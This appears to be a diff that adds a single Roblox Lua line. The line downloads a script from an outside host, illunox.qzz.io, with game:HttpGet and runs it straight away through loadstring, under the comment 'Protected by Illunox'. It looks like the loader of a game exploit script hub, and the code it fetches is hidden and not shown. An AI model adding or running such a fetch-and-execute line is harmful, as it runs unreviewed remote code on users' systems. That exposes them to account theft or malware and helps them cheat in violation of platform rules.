@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://illunox.qzz.io/api/scripts/a8a6d1fade054b01af18fcb5a777eb7f"))() -- Protected by Illunox
